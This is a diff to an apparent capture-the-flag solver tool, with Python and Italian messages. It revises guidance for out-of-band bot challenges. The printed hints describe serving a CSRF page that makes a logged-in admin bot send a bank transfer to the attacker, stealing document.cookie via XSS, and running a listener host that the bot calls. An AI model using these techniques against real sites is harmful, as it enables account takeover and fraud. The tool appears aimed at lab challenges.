@@ -1068,10 +1068,16 @@ def _oob_auto(site, form, pf, myurl, got, wait=30):
     if got:
         print(f"\n      [AUTO] FLAG: {next(iter(got))}")
         return got
-    if seen and payload:
-        print("      [AUTO] bot passato e CSRF partita, ma nessuna flag: il form sensibile ha")
-        print("             forse un token CSRF o SameSite blocca il cookie. Prova XSS stored,")
-        print("             o adatta il payload (./solver oob con un tuo URL che serve la pagina).")
+    mixed = site.startswith("http://") and myurl.startswith("https://")
+    if seen and payload and mixed:
+        print("      [AUTO] bot passato ma saldo invariato. CAUSA: la pagina CSRF e' servita")
+        print(f"             in https ({myurl.split('/')[2]}) mentre la challenge e' http -> il")
+        print("             browser blocca il POST (mixed content). Servi la pagina in HTTP:")
+        print(f"             nel LAB usa il listener locale, oppure  ./solver oob '{site}' http://TUO:PORTA/x")
+    elif seen and payload:
+        print("      [AUTO] bot passato ma saldo invariato: il bonifico CSRF non e' andato.")
+        print("             Possibili cause: SameSite sul cookie del bot, o un token anti-CSRF.")
+        print("             Prova un URL tuo con payload adattato, o XSS stored se la CSP lo permette.")
     else:
         print("      [AUTO] il bot e' passato ma senza flag." if seen
               else "      [AUTO] nessuna richiesta dal bot (URL non raggiungibile?).")
@@ -2744,15 +2750,17 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
             steps += ["GATE PROOF-OF-WORK: da risolvere prima di inviare il form.",
                       "  il solver riconosce lo schema sha256 e lo risolve dal vivo (vedi [AUTO])."]
         if _oob:
-            steps += ["BOT / OOB: l'app apre un URL che fornisci TU (headless non basta: serve un "
-                      "tuo host raggiungibile dal bot).",
-                      "  1) avvia il listener:   python3 -m http.server 8000   (poi esponilo: IP "
-                      "del lab o un tunnel) e prendi l'URL pubblico",
-                      f"  2) fai tutto in un colpo:   ./solver oob '{start}' http://TUO_HOST:8000/x",
-                      "     (registra+accede, risolve la POW e invia il tuo URL)",
-                      "  3) guarda i log del listener: quando il bot apre il link ricavi cookie/flag;",
-                      "     oppure la tua pagina fa una CSRF (auto-invio di un form sensibile "
-                      "dall'admin), o un XSS che ruba document.cookie se non c'e' CSP."]
+            _scheme = urllib.parse.urlsplit(start).scheme
+            steps += ["BOT/OOB: un bot (browser loggato, di solito admin) apre l'URL che gli dai.",
+                      "  Vuoi un'AZIONE del bot sulla challenge (CSRF): un furto-cookie via XSS",
+                      "  di solito non passa per via della CSP.",
+                      "  Il solver ha gia' fatto da solo: POW, pagina CSRF (bonifico bot->te) e invio URL.",
+                      f"  SCHEMA: la challenge e' {_scheme}:// -> servi la pagina sullo STESSO schema.",
+                      ("  Un tunnel https verso una challenge http e' BLOCCATO (mixed content):"
+                       if _scheme == "http" else "  https ok: nessun problema di mixed content."),
+                      "  Nel LAB usa il listener locale http (./solver oob da solo lo sceglie).",
+                      "  Poi ricontrolla il TUO saldo: se e' salito, la CSRF ha funzionato -> cerca",
+                      "  la flag nel tuo account. Forzare un URL tuo:  ./solver oob '" + start + "' <url>"]
 
         def _gate_run(got, _m=_money, _p=_has_pow):
             if _m:
@@ -3035,11 +3043,11 @@ def _guided_try(i, a):
     tried = TRACE[n0:]
     print(f"\n  nessuna flag da questa pista ({_LIVE_N[0]} richieste; vedile tutte con 't', "
           "salvale con 's').")
-    if tried:
+    if tried and not a.get("steps"):     # sulla pista guidata (steps) il dump confonde: lo salto
         print("  Ultimi comandi reali tentati (copia-incolla, adattali a mano):")
         for note, cmd in tried[-5:]:
             print(f"    $ {cmd}")
-    print("  Se non basta, ecco i passi manuali:")
+    print("  Guida passo-passo:" if a.get("steps") else "  Se non basta, ecco i passi manuali:")
     _print_alt(i, a)
 
 
